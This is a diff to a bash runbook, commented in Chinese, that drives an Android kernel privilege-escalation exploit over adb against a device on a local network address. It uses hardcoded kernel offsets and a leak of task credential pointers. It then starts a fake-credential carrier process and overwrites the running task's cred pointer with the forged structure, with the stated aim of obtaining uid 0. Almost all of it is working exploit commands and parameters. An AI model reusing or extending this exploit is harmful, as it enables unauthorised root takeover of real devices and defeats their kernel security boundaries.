@@ -1,6 +1,6 @@
 #!/bin/bash
 # 判据 B 全流程 runbook（设备回来后逐条跑）
-ADB="adb -s 192.168.31.142:5555"; BIN=/tmp/glf.d3      # b082c31b
+ADB="adb -s 192.168.31.142:5555"; BIN=/tmp/glf.d4      # 43190ccb (A246 自带 fake user_ns)
 CH_PC=0x2c4d990          # boot_id 的 .data 槽 - 8
 CH_LOGGERS=0x2ba5dc8     # &loggers[0][0]
 step(){ echo; echo "=== $* ==="; }
@@ -35,13 +35,13 @@ run root "G12_CLEAN1=1 G12_R1ONLY=1 G12_R1_PC_REL=$CH_PC G12_R1_RIGHT_CUR=0x7f8 
 alive || { echo "[C] 崩了"; exit 1; }
 B2=$(bid); echo "[C] boot_id=$B2   ← 16B = {task->cred(被 pc 破坏), task->real_cred}"
 
-step "D. 用泄漏到的 cred 继续读（user/user_ns@+0x60, group_info/security 分两次）"
-echo "  用法: 把 C/D 的 boot_id 16 进制串解析回两个 8B 指针，然后把 CH_PC 指向 cred+off"
-echo "  例: right_cur 不能用（不是 task 字段）⇒ 改用 G12_R1_RIGHT_REL 或临时加 CRED_OFF 开关"
+step "D. 起 fake cred 载体进程（无需任何读：cred/user_ns/security 全自控）"
+timeout 60 $ADB shell 'cd /data/local/tmp && (setsid nohup ./glfZ credstamp > oC.txt 2>&1 &); sleep 2; cat oC.txt; echo "--- addr file ---"; cat gl_cred_addr 2>/dev/null' 2>&1|head -5
+CRED=$(timeout 20 $ADB shell 'cat /data/local/tmp/gl_cred_addr 2>/dev/null' | awk '{print $1}' | tr -d '\r')
+echo "[D] cred_addr=$CRED"
+[ -n "$CRED" ] || { echo "[D] 载体失败 ⇒ 停"; exit 1; }
 
-step "E. 起 fake cred 载体进程"
-timeout 60 $ADB shell 'cd /data/local/tmp && (G12_CRED_USER_NS=<un> G12_CRED_USER=<u> G12_CRED_GROUP_INFO=<g> G12_CRED_SECURITY=<s> setsid nohup ./glfZ credstamp > oC.txt 2>&1 &); sleep 2; cat oC.txt; cat gl_cred_addr' 2>&1|head -4
-
-step "F. 一次写 *(task->cred) = fake_cred"
-echo "  ./glfZ root  G12_CLEAN1=1 G12_R1ONLY=1 G12_R1_PC_CUR=0x7f0 G12_R1_RIGHT_CRED=1 + WALK_SCHED/SKIP_TRIGGER"
-echo "  ⇒ 输出里的 [ids] uid=... euid=... 应变为 0"
+step "E. 一次写 *(task->cred) = fake_cred，然后看 [ids]"
+run root "G12_CLEAN1=1 G12_R1ONLY=1 G12_R1_PC_CUR=0x7f0 G12_R1_RIGHT_CRED=1 G12_TASK_FROM_CUR=1 G12_WALK_SCHED=1 G12_SKIP_TRIGGER=1"
+timeout 20 $ADB shell 'grep -aE "\[ids\]|r1-single|after write" /data/local/tmp/oR.txt /data/local/tmp/gl12.log 2>/dev/null | tail -4'
+alive && echo "[E] 设备存活；若 [ids] uid=0 ⇒ 判据 B 达成"
